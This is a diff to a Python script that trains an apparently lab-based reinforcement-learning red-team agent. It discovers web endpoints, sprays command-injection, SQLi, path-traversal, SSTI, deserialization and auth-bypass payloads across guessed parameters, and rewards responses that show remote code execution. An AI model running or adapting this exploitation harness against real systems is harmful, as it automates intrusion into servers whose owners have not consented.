@@ -101,8 +101,36 @@ def show_status():
     print(f'\033[91m{"="*65}\033[0m\n')
 
 
-async def train_technique(technique, target, port, meta, distiller, progress):
-    """Train one technique. Returns True if passed."""
+async def discover_endpoints(target, port):
+    """Discover live endpoints on the target for curriculum training."""
+    from tools.red.web_exploit import _http_request
+    endpoints = [
+        '/', '/cgi-bin/', '/cgi-bin/health', '/cgi-bin/status',
+        '/cgi-bin/admin_panel', '/cgi-bin/nettools', '/cgi-bin/.debug',
+        '/ping.php', '/lookup.php', '/page.php', '/view.php', '/api.php',
+        '/status.php', '/info.php', '/index.php',
+        '/admin/', '/.backup/', '/uploads/', '/flag.txt',
+        '/.backup/config.php.bak', '/robots.txt',
+    ]
+    live = {}
+    for ep in endpoints:
+        try:
+            st, body, _ = await _http_request(target, port, ep, timeout=3)
+            if st == 200 and len(body) > 10:
+                live[ep] = body[:300]
+        except:
+            pass
+    return live
+
+
+async def train_technique(technique, target, port, meta, distiller, progress, live_endpoints=None):
+    """Train one technique against the live target.
+
+    Discovers real endpoints, sends real payloads, and updates
+    both the DQN neural network and the legacy Q-table based
+    on actual server responses. A technique PASSES when we
+    achieve RCE with at least one of its payloads.
+    """
     from agents.red_team.specialist_base import AttackContext
     from tools.red.web_exploit import _http_request
     from engine.exploit_evolution import score_response
@@ -115,20 +143,53 @@ async def train_technique(technique, target, port, meta, distiller, progress):
 
     print(f'    Training {tid}: {technique.name}...', flush=True)
 
-    # Test each payload for this technique
+    # Use pre-discovered endpoints or discover now
+    if live_endpoints is None:
+        live_endpoints = await discover_endpoints(target, port)
+
+    # Filter to endpoints likely relevant to this specialist
+    # CGI endpoints for cmdi, .php for path/ssti/deser, api for deser/auth
+    relevant_eps = list(live_endpoints.keys())
+    if technique.specialist == 'cmdi':
+        relevant_eps = [e for e in relevant_eps if 'cgi-bin' in e or '.php' in e] or relevant_eps[:5]
+    elif technique.specialist == 'path':
+        relevant_eps = [e for e in relevant_eps if '.php' in e] or relevant_eps[:5]
+    elif technique.specialist == 'sqli':
+        relevant_eps = [e for e in relevant_eps if '.php' in e or 'api' in e] or relevant_eps[:5]
+    elif technique.specialist == 'ssti':
+        relevant_eps = [e for e in relevant_eps if '.php' in e or 'view' in e or 'page' in e] or relevant_eps[:5]
+    elif technique.specialist == 'deser':
+        relevant_eps = [e for e in relevant_eps if 'api' in e or '.php' in e] or relevant_eps[:5]
+
+    # Build context for neural Q-learner
+    ctx = AttackContext(target=target, port=port, endpoints=relevant_eps)
+
+    # Smart param selection based on specialist type
+    if technique.specialist == 'cmdi':
+        params = ['cmd', 'c', 'exec', 'command', 'host', 'target', 'action', 'check', 'do']
+    elif technique.specialist == 'sqli':
+        params = ['id', 'user', 'search', 'q', 'query', 'name', 'cat', 'order']
+    elif technique.specialist == 'path':
+        params = ['file', 'path', 'page', 'p', 'template', 'include', 'doc', 'view']
+    elif technique.specialist == 'ssti':
+        params = ['name', 'template', 'input', 'q', 'search', 'msg', 'text']
+    elif technique.specialist == 'deser':
+        params = ['data', 'payload', 'object', 'input', 'action']
+    elif technique.specialist == 'auth':
+        params = ['auth', 'token', 'key', 'role', 'admin', 'user', 'login']
+    else:
+        params = ['cmd', 'c', 'exec', 'action', 'input', 'target']
+
     successes = 0
     attempts = 0
 
-    for payload in technique.payloads[:10]:  # Max 10 payloads per technique
+    # ── Test each payload for this technique ──
+    for payload in technique.payloads[:10]:
         if not payload:
             continue
         attempts += 1
 
-        # Try the payload on common endpoints and params
-        endpoints = ['/', '/index.php', '/api.php', '/page.php', '/cgi-bin/test']
-        params = ['cmd', 'c', 'exec', 'action', 'input', 'q', 'host', 'target', 'file', 'p']
-
-        for ep in endpoints:
+        for ep in relevant_eps[:5]:
             for param in params[:5]:
                 try:
                     enc = urllib.parse.quote(payload)
@@ -136,40 +197,58 @@ async def train_technique(technique, target, port, meta, distiller, progress):
                     rce = 'uid=' in body and 'gid=' in body
                     fitness = score_response(st, body)
 
-                    # Update specialist Q-table
-                    ctx = AttackContext(target=target, port=port)
+                    # Update BOTH neural DQN and legacy Q-table
                     state = spec.get_specialist_state_key(ctx)
-                    action = technique.category
                     reward = 10.0 if rce else fitness * 5 - 1
-                    spec.update_q_value(state, action, reward, state)
+                    # Neural DQN update
+                    spec.neural_q.update(state, technique.category, reward, state,
+                                         done=rce, context={'endpoints': relevant_eps})
+                    # Legacy Q-table update
+                    spec.update_q_value(state, technique.category, reward, state)
 
                     if rce:
                         successes += 1
-                        print(f'      ✓ RCE with payload on {ep}?{param}=', flush=True)
+                        print(f'      \033[92m✓ RCE with payload on {ep}?{param}=\033[0m', flush=True)
                         break
+                    elif fitness > 0.3:
+                        print(f'      \033[93m~ Partial ({fitness:.1f}) on {ep}?{param}=\033[0m', flush=True)
                 except:
                     pass
             if successes > 0:
                 break
 
-    # Also test bypass variants
+    # ── Test bypass variants ──
     for defense, bypasses in technique.bypasses.items():
+        if successes > 0:
+            break
         for bypass_payload in bypasses[:3]:
             attempts += 1
-            for ep in ['/index.php', '/cgi-bin/test']:
-                for param in ['cmd', 'c', 'exec']:
+            for ep in relevant_eps[:3]:
+                for param in params[:3]:
                     try:
                         enc = urllib.parse.quote(bypass_payload)
                         st, body, _ = await _http_request(target, port, f'{ep}?{param}={enc}', timeout=5)
+                        rce = 'uid=' in body and 'gid=' in body
                         fitness = score_response(st, body)
-                        ctx = AttackContext(target=target, port=port)
+
                         state = spec.get_specialist_state_key(ctx)
-                        reward = fitness * 5 - 1
+                        reward = 10.0 if rce else fitness * 5 - 1
+                        spec.neural_q.update(state, technique.category, reward, state,
+                                             done=rce, context={'endpoints': relevant_eps})
                         spec.update_q_value(state, technique.category, reward, state)
+
+                        if rce:
+                            successes += 1
+                            print(f'      \033[92m✓ RCE with bypass ({defense}) on {ep}?{param}=\033[0m', flush=True)
+                            break
                     except:
                         pass
+                if successes > 0:
+                    break
+            if successes > 0:
+                break
 
-    # Record result
+    # ── Record result ──
     status = 'PASSED' if successes >= 1 else 'TRAINING'
     progress['techniques'][tid] = {
         'status': status,
@@ -229,6 +308,19 @@ async def run_curriculum(specialist_filter=None, resume=False, target='44.222.18
     session_failed = 0
     start_time = time.time()
 
+    # ── Map specialist domains to target difficulty levels ──
+    # Each specialist needs a target that has its type of vulnerability.
+    # We deploy the right target before training each specialist's techniques.
+    SPECIALIST_TO_TARGET = {
+        'cmdi': 'easy',          # Direct command injection on /cgi-bin/health
+        'sqli': 'mysql',         # MySQL target for SQLi techniques
+        'path': 'php_hard',      # PHP LFI target for path traversal
+        'ssti': 'php_medium',    # PHP with possible injection
+        'deser': 'php_insane',   # PHP deserialization target
+        'auth': 'medium',        # Auth bypass on /cgi-bin/admin_panel
+        'brute': 'redis',        # Redis/FTP/MySQL service exploits
+    }
+
     # Group by specialist
     by_specialist = {}
     for t in techniques:
@@ -238,8 +330,28 @@ async def run_curriculum(specialist_filter=None, resume=False, target='44.222.18
         print(f'\n  \033[96m▶ {sid.upper()} SPECIALIST ({len(techs)} techniques)\033[0m', flush=True)
         print(f'  {"─"*55}', flush=True)
 
+        # Deploy the right target for this specialist
+        target_level = SPECIALIST_TO_TARGET.get(sid, 'easy')
+        print(f'  \033[90mDeploying {target_level} target for {sid}...\033[0m', flush=True)
+        try:
+            import subprocess
+            subprocess.run(
+                ['python3', 'data/target_levels.py', target_level],
+                capture_output=True, timeout=45, cwd=str(Path(__file__).parent.parent)
+            )
+            await asyncio.sleep(3)  # Let target settle
+        except Exception as e:
+            print(f'  \033[91mDeploy failed: {e}\033[0m', flush=True)
+
+        # Discover endpoints on the deployed target
+        live_endpoints = await discover_endpoints(target, port)
+        print(f'  \033[90mFound {len(live_endpoints)} live endpoints\033[0m', flush=True)
+
         for i, technique in enumerate(techs):
-            result = await train_technique(technique, target, port, meta, distiller, progress)
+            result = await train_technique(
+                technique, target, port, meta, distiller, progress,
+                live_endpoints=live_endpoints
+            )
             if result:
                 session_passed += 1
             else:
@@ -248,7 +360,10 @@ async def run_curriculum(specialist_filter=None, resume=False, target='44.222.18
             # Save progress every 5 techniques
             if (i + 1) % 5 == 0:
                 save_progress(progress)
-                # Save specialist models
+                # Save neural DQN models
+                for s_id, spec in meta.specialists.items():
+                    spec.save_model()
+                # Also save legacy Q-tables for compatibility
                 model_data = {'meta_q_table': meta.q_table, 'specialists': {}}
                 for s_id, spec in meta.specialists.items():
                     model_data['specialists'][s_id] = {
